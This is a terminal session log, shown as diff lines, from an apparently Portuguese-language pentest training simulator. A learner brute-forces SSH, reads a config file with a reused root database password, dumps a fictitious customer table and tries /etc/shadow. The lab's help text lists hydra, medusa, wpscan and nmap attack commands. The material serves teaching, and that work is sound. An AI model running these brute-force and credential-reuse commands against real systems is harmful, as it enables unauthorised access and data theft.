+CREATE TABLE clientes (id INT, nome VARCHAR(80), cpf VARCHAR(14), email VARCHAR(80));
+INSERT INTO clientes VALUES (1,'Cliente Exemplo A','000.000.000-00','a@lab.test');
+INSERT INTO clientes VALUES (2,'Cliente Exemplo B','111.111.111-11','b@lab.test');
+INSERT INTO clientes VALUES (3,'Cliente Exemplo C','222.222.222-22','c@lab.test');
+-- senha do banco: ver /var/www/config.php
+msfadmin@appserver01:~$ car /var/www/config.php
+car: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ cat /var/www/config.php
+<?php
+// Config da aplicacao (LAB)
+$db_host='192.168.56.104';
+$db_user='root';
+$db_pass='toor';  // REUSO DE SENHA -> abre o dbserver!
+?>
+msfadmin@appserver01:~$ mysql -u root -ptoor -h 192.168.56.104 -e "select * from loja_clientes.ql"
+id	nome	cpf	email
+1	Cliente Exemplo A	000.000.000-00	a@lab.test
+2	Cliente Exemplo B	111.111.111-11	b@lab.test
+3	Cliente Exemplo C	222.222.222-22	c@lab.test
+msfadmin@appserver01:~$ mysql -u root -ptoor -h 192.168.56.104 
+[+] Conectado ao MySQL.
+Use -e "<query>". Ex.: -e "show databases;"  ou  -e "select * from loja.clientes;"
+msfadmin@appserver01:~$ ssh msfadim@192.168.56.101 ; cat/vat/log/auth.log
+msfadim@192.168.56.101's password: 
+Permission denied, please try again.
+(no lab, só entram usuários cuja senha você já quebrou — ex.: msfadmin@192.168.56.101)
+msfadmin@appserver01:~$ exit
+logout
+Connection to 192.168.56.101 closed.
+root@kali:~# ssh msfadim@192.168.56.101 ; cat/vat/log/auth.log
+msfadim@192.168.56.101's password: 
+Permission denied, please try again.
+(no lab, só entram usuários cuja senha você já quebrou — ex.: msfadmin@192.168.56.101)
+root@kali:~# ssh msfadim@192.168.56.101
+msfadim@192.168.56.101's password: 
+Permission denied, please try again.
+(no lab, só entram usuários cuja senha você já quebrou — ex.: msfadmin@192.168.56.101)
+root@kali:~# ssh msfadim@192.168.56.103
+msfadim@192.168.56.103's password: 
+Permission denied, please try again.
+(no lab, só entram usuários cuja senha você já quebrou — ex.: msfadmin@192.168.56.101)
+root@kali:~# ssh msfadmin@192.168.56.101 ; cat/vat/log/auth.log
+msfadmin@192.168.56.101's password: 
+[+] autenticado com a senha 'msfadmin' (que você quebrou no brute force)
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+Último login: Fri, 04 Dec 2026 11:50:08 GMT
+Você está DENTRO do alvo 192.168.56.101 como msfadmin.
+Explore: ls -la · cat backup_clientes.sql · cat /var/www/config.php · cat /var/log/auth.log · exit
+msfadmin@appserver01:~$ cat/vat/log/auth.log
+cat/vat/log/auth.log: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ cat /vat/log/auth.log
+cat: /vat/log/auth.log: No such file or directory
+msfadmin@appserver01:~$ cat /var/log/auth.log
+Mai 01 10:10:00 appserver01 sshd[2100]: Failed password for msfadmin from 192.168.56.10 port 40000 ssh2
+Mai 01 10:11:01 appserver01 sshd[2101]: Failed password for msfadmin from 192.168.56.10 port 40007 ssh2
+Mai 01 10:12:02 appserver01 sshd[2102]: Failed password for msfadmin from 192.168.56.10 port 40014 ssh2
+Mai 01 10:13:03 appserver01 sshd[2103]: Failed password for msfadmin from 192.168.56.10 port 40021 ssh2
+Mai 01 10:14:04 appserver01 sshd[2104]: Failed password for msfadmin from 192.168.56.10 port 40028 ssh2
+Mai 01 10:15:05 appserver01 sshd[2105]: Failed password for msfadmin from 192.168.56.10 port 40035 ssh2
+Mai 01 10:16:06 appserver01 sshd[2106]: Failed password for msfadmin from 192.168.56.10 port 40042 ssh2
+Mai 01 10:17:07 appserver01 sshd[2107]: Failed password for msfadmin from 192.168.56.10 port 40049 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: Accepted password for msfadmin from 192.168.56.10 port 40590 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: pam_unix(sshd:session): session opened for user msfadmin
+msfadmin@appserver01:~$ ls
+backup_clientes.sql  notas.txt
+msfadmin@appserver01:~$ cd /
+msfadmin@appserver01:/$ ls
+home  var  etc
+msfadmin@appserver01:/$ cd /home
+msfadmin@appserver01:/home$ ls
+msfadmin
+msfadmin@appserver01:/home$ cd / msfadmin
+msfadmin@appserver01:/$ ls
+home  var  etc
+msfadmin@appserver01:/$ cd /home
+msfadmin@appserver01:/home$ ls
+msfadmin
+msfadmin@appserver01:/home$ ls
+msfadmin
+msfadmin@appserver01:/home$ cd /
+msfadmin@appserver01:/$ ls
+home  var  etc
+msfadmin@appserver01:/$ cd /var
+msfadmin@appserver01:/var$ ls
+www  log
+msfadmin@appserver01:/var$ cd /log
+cd: /log: No such file or directory
+msfadmin@appserver01:/var$ cd log
+msfadmin@appserver01:/var/log$ ls
+auth.log
+msfadmin@appserver01:/var/log$ cd auth.log
+cd: auth.log: Not a directory
+msfadmin@appserver01:/var/log$ cd /auth.log
+cd: /auth.log: No such file or directory
+msfadmin@appserver01:/var/log$ sudo pwd /auth.log
+/var/log
+msfadmin@appserver01:/var/log$ ls
+auth.log
+msfadmin@appserver01:/var/log$ help
+COMANDOS DISPONÍVEIS NO LAB  (simulador — nada é enviado à rede real)
+▶ Quer o passo a passo das 7 fases? digite  roteiro
+Fase 1 — OSINT / Google Hacking
+  theHarvester -d planaltolab.com -b all   → e-mails e subdomínios (vira lista de usuários)
+  dnsrecon -d planaltolab.com              → subdomínios → IPs
+  google "site:planaltolab.com inurl:login"  → treino de dorks
+Fase 2 — Encontrar brechas
+  nmap --script vuln 192.168.56.102        → scripts de vulnerabilidade (NSE)
+  nikto -h http://192.168.56.103           → varredura de brechas web
+Descoberta e varredura — nmap
+  nmap -sn 192.168.56.0/24            → descobre hosts vivos (ping scan, sem portas)
+  nmap 192.168.56.101                 → scan padrão (1000 portas TCP)
+  nmap -p 22,80,445 192.168.56.101    → portas específicas
+  nmap -p- 192.168.56.103             → todas as 65535 portas
+  nmap -sV 192.168.56.101             → detecção de versão dos serviços
+  nmap -O  192.168.56.102             → detecção de sistema operacional
+  nmap -A  192.168.56.101             → agressivo (-sV, -O, scripts e traceroute)
+  nmap -sC 192.168.56.101             → scripts padrão (NSE)
+  nmap --script smb-os-discovery 192.168.56.102
+  nmap -Pn 192.168.56.105             → não faz ping antes (host 'morto')
+  nmap -sV -oN scans/saida.txt 192.168.56.104   → salva o resultado
+Enumeração
+  nc -nv 192.168.56.101 21            → banner grabbing com netcat
+  smbclient -L //192.168.56.101/ -N   → lista compartilhamentos SMB
+  enum4linux 192.168.56.102           → enumera SMB/usuários/shares
+  searchsploit vsftpd                 → procura exploits por serviço/versão
+Força bruta — Medusa / Hydra
+  wc -l wordlist.txt                  → tamanho da wordlist   (há também users.txt)
+  medusa -h 192.168.56.101 -u msfadmin -P wordlist.txt -M ssh
+  medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ftp -f   (-f para na 1ª senha)
+  medusa -h 192.168.56.102 -u administrator -P wordlist.txt -M smbnt
+  hydra  -l gerson -P wordlist.txt ssh://192.168.56.101
+  hydra  -L users.txt -P wordlist.txt 192.168.56.104 ssh
+  módulos -M: ssh, ftp, smbnt, mysql, http  ·  a senha só é achada se estiver na wordlist
+Fase 4/5 (web) — montar wordlist e atacar login
+  echo "gerson" >> users.txt                → cria/edita arquivos (redirecionamento)
+  cewl http://192.168.56.103 > custom.txt   → wordlist com palavras do site
+  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+  wpscan --url http://192.168.56.103 --enumerate u   → enumera usuários do WordPress
+  wpscan --url http://192.168.56.103 -U users.txt -P custom.txt
+Fase 6 — Pós-exploração (loot)
+  ssh msfadmin@192.168.56.101               → entra no alvo que você quebrou
+  cat backup_clientes.sql / cat /var/www/config.php / cat /var/log/auth.log / exit
+  mysql -u root -ptoor -h 192.168.56.104 -e "select * from loja.clientes;"
+Rede e sistema
+  ping / arp -a / ifconfig / ip a / netstat -tuln / dig / whois / route
+  ls / cd / cat / pwd / whoami / id / uname -a / clear / history / man 
+Botões no topo:  alvos (mapa da rede) · help · clear · reset   ·   guia completo: roteiro
+msfadmin@appserver01:/var/log$ cat auth.log
+Mai 01 10:10:00 appserver01 sshd[2100]: Failed password for msfadmin from 192.168.56.10 port 40000 ssh2
+Mai 01 10:11:01 appserver01 sshd[2101]: Failed password for msfadmin from 192.168.56.10 port 40007 ssh2
+Mai 01 10:12:02 appserver01 sshd[2102]: Failed password for msfadmin from 192.168.56.10 port 40014 ssh2
+Mai 01 10:13:03 appserver01 sshd[2103]: Failed password for msfadmin from 192.168.56.10 port 40021 ssh2
+Mai 01 10:14:04 appserver01 sshd[2104]: Failed password for msfadmin from 192.168.56.10 port 40028 ssh2
+Mai 01 10:15:05 appserver01 sshd[2105]: Failed password for msfadmin from 192.168.56.10 port 40035 ssh2
+Mai 01 10:16:06 appserver01 sshd[2106]: Failed password for msfadmin from 192.168.56.10 port 40042 ssh2
+Mai 01 10:17:07 appserver01 sshd[2107]: Failed password for msfadmin from 192.168.56.10 port 40049 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: Accepted password for msfadmin from 192.168.56.10 port 40590 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: pam_unix(sshd:session): session opened for user msfadmin
+msfadmin@appserver01:/var/log$ ls /auth.log
+ls: cannot access '/auth.log': No such file or directory
+msfadmin@appserver01:/var/log$ ifconfig auth.log
+eth0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 192.168.56.10  netmask 255.255.255.0  broadcast 192.168.56.255
+        ether 08:00:27:10:10:10  txqueuelen 1000  (Ethernet)
+        RX packets 1428  bytes 192844 (188.3 KiB)
+        TX packets 1109  bytes 142233 (138.9 KiB)
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+msfadmin@appserver01:/var/log$ uname -a
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+msfadmin@appserver01:/var/log$ history
+    1  theHarvester -d planaltolab.com -b all
+    2  nmap -sn 192.168.56.101
+    3  nmap -sn 192.168.56.102
+    4  nmap -sn 192.168.56.102
+    5  nmap -sn 192.168.56.103
+    6  nmap -sn 192.168.56.104
+    7  nmap -sn 192.168.56.1
+    8  nmap script --vuln 192.168.56.101
+    9  nmap --script vuln 192.168.56.101
+   10  nikito -h https://192.168.56.101
+   11  nikito -h https://192.168.56.103
+   12  nikito -h http://192.168.56.1013
+   13  nikito -h http://192.168.56.101
+   14  nikito -h http://192.168.56.103
+   15  nikto -h http://192.168.56.101
+   16  nikto -h http://192.168.56.102
+   17  nikto -h http://192.168.56.103
+   18  nikto -h http://192.168.56.104
+   19  nikto -h http://192.168.56.1
+   20  nmap -sn 192.168.56.101/21
+   21  nmap -sv -o 192.168.56.101/21
+   22  nmap -sv -o 192.168.56.101/22
+   23  nmap -sv -o 192.168.56.101/3306
+   24  enum4linux 192.168.56.101
+   25  enum4linux 192.168.56.102
+   26  enum4linux 192.168.56.103
+   27  enum4linux 192.168.56.104
+   28  enum4linux 192.168.56.1
+   29  echo "administrador" >> users.txt
+   30  cat users.txt
+   31  echo "gabriel" >> users.txt
+   32  cat users.txt
+   33  cewl http://192.168.56.101
+   34  cewl http://192.168.56.103
+   35  open planalto
+   36  help
+   37  pwd planalto
+   38  ping 
+   39  cd /onibus
+   40  Medusa -h 192.168.56.101 -u users.txt -p wordlist.txt -m ssh -f
+   41  Medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -F
+   42  Medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -F hydra -1 admin -P custom.txt 192.168.56.103 http-post-fomr”/login.php:user=”USER”&pass=”PASS”:Invalid”
+   43  medusa -h 192.168.56.101 -U users.txt -P wordlist.txt -M ssh -f
+   44  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+   45  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^msfadmin^&pass=^msfadmin^:Invalid"
+   46  msfadmin
+   47  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+   48  -p msfadmin
+   49  ssh msfadmin@192.168.56.101
+   50  ls
+   51  cat backup_clientes.sql
+   52  ver /var/www/config/php
+   53  ver /var/www/config.php
+   54  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+   55  -p
+   56  exit
+   57  cewl http://192.168.56.103 > custom.txt  
+   58  wc -l custom.txt   
+   59  hydra -l admin -P custom.txt 192.168.56.103 http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid"
+   60  wpscan --url http://192.168.56.103 -U user.txt -P custom.txt
+   61  ssh /192.168.56.103
+   62  ssh msfadmin/192.168.56.103
+   63  ssh msfadmin/192.168.56.101
+   64  ssh msfadmin@192.168.56.101
+   65  cat backup_clientes.sql
+   66  car /var/www/config.php
+   67  cat /var/www/config.php
+   68  mysql -u root -ptoor -h 192.168.56.104 -e "select * from loja_clientes.ql"
+   69  mysql -u root -ptoor -h 192.168.56.104 
+   70  ssh msfadim@192.168.56.101 ; cat/vat/log/auth.log
+   71  exit
+   72  ssh msfadim@192.168.56.101 ; cat/vat/log/auth.log
+   73  ssh msfadim@192.168.56.101
+   74  ssh msfadim@192.168.56.103
+   75  ssh msfadmin@192.168.56.101 ; cat/vat/log/auth.log
+   76  cat/vat/log/auth.log
+   77  cat /vat/log/auth.log
+   78  cat /var/log/auth.log
+   79  ls
+   80  cd /
+   81  ls
+   82  cd /home
+   83  ls
+   84  cd / msfadmin
+   85  ls
+   86  cd /home
+   87  ls
+   88  ls
+   89  cd /
+   90  ls
+   91  cd /var
+   92  ls
+   93  cd /log
+   94  cd log
+   95  ls
+   96  cd auth.log
+   97  cd /auth.log
+   98  sudo pwd /auth.log
+   99  ls
+  100  help
+  101  cat auth.log
+  102  ls /auth.log
+  103  ifconfig auth.log
+  104  uname -a
+  105  history
+msfadmin@appserver01:/var/log$ ssh msfadmin@192.168.56.101
+msfadmin@192.168.56.101's password: 
+[+] autenticado com a senha 'msfadmin' (que você quebrou no brute force)
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+Último login: Fri, 04 Dec 2026 11:57:49 GMT
+Você está DENTRO do alvo 192.168.56.101 como msfadmin.
+Explore: ls -la · cat backup_clientes.sql · cat /var/www/config.php · cat /var/log/auth.log · exit
+msfadmin@appserver01:~$ cat /var/log/auth.log
+Mai 01 10:10:00 appserver01 sshd[2100]: Failed password for msfadmin from 192.168.56.10 port 40000 ssh2
+Mai 01 10:11:01 appserver01 sshd[2101]: Failed password for msfadmin from 192.168.56.10 port 40007 ssh2
+Mai 01 10:12:02 appserver01 sshd[2102]: Failed password for msfadmin from 192.168.56.10 port 40014 ssh2
+Mai 01 10:13:03 appserver01 sshd[2103]: Failed password for msfadmin from 192.168.56.10 port 40021 ssh2
+Mai 01 10:14:04 appserver01 sshd[2104]: Failed password for msfadmin from 192.168.56.10 port 40028 ssh2
+Mai 01 10:15:05 appserver01 sshd[2105]: Failed password for msfadmin from 192.168.56.10 port 40035 ssh2
+Mai 01 10:16:06 appserver01 sshd[2106]: Failed password for msfadmin from 192.168.56.10 port 40042 ssh2
+Mai 01 10:17:07 appserver01 sshd[2107]: Failed password for msfadmin from 192.168.56.10 port 40049 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: Accepted password for msfadmin from 192.168.56.10 port 40590 ssh2
+Mai 01 10:19:02 appserver01 sshd[2190]: pam_unix(sshd:session): session opened for user msfadmin
+msfadmin@appserver01:~$ ls -la
+total 5
+drwxr-xr-x 1 root root  4096 Mar 12 10:01 .
+drwxr-xr-x 1 root root  4096 Mar 12 10:00 ..
+-rw-r--r-- 1 root root   458 Mar 12 10:06 backup_clientes.sql
+-rw-r--r-- 1 root root    58 Mar 12 10:00 notas.txt
+drwxr-xr-x 1 root root  4096 Mar 12 10:01 .ssh
+msfadmin@appserver01:~$ cat backup_clientes.sql
+-- Backup LAB (dados 100% FICTÍCIOS para treino)
+-- appserver01 / loja planalto
+CREATE TABLE clientes (id INT, nome VARCHAR(80), cpf VARCHAR(14), email VARCHAR(80));
+INSERT INTO clientes VALUES (1,'Cliente Exemplo A','000.000.000-00','a@lab.test');
+INSERT INTO clientes VALUES (2,'Cliente Exemplo B','111.111.111-11','b@lab.test');
+INSERT INTO clientes VALUES (3,'Cliente Exemplo C','222.222.222-22','c@lab.test');
+-- senha do banco: ver /var/www/config.php
+msfadmin@appserver01:~$ cat /var/www/config.php
+<?php
+// Config da aplicacao (LAB)
+$db_host='192.168.56.104';
+$db_user='root';
+$db_pass='toor';  // REUSO DE SENHA -> abre o dbserver!
+?>
+msfadmin@appserver01:~$ ssh msfadmin@192.168.56.101   
+msfadmin@192.168.56.101's password: 
+[+] autenticado com a senha 'msfadmin' (que você quebrou no brute force)
+Linux appserver01 5.4.0 #1 SMP x86_64 GNU/Linux
+Último login: Fri, 04 Dec 2026 12:05:04 GMT
+Você está DENTRO do alvo 192.168.56.101 como msfadmin.
+Explore: ls -la · cat backup_clientes.sql · cat /var/www/config.php · cat /var/log/auth.log · exit
+msfadmin@appserver01:~$ ls
+backup_clientes.sql  notas.txt
+msfadmin@appserver01:~$ /
+/: command not found  (digite 'help' para ver o que o lab suporta)
+msfadmin@appserver01:~$ cd /
+msfadmin@appserver01:/$ ls
+home  var  etc
+msfadmin@appserver01:/$ cd etc
+msfadmin@appserver01:/etc$ ls
+passwd  shadow
+msfadmin@appserver01:/etc$ medusa -h 192.168.56.101 -u msfadmin -p msfadmin -M ssh
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks
+ACCOUNT CHECK: [ssh] Host: 192.168.56.101 (1/1) User: msfadmin (1/1) Password: msfadmin (1/1)
+ACCOUNT FOUND: [ssh] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+[+] Medusa: 1 credencial(is) válida(s) encontrada(s).
+msfadmin@appserver01:/etc$ ls
+passwd  shadow
+msfadmin@appserver01:/etc$ cat shadow
+cat: shadow: Permission denied
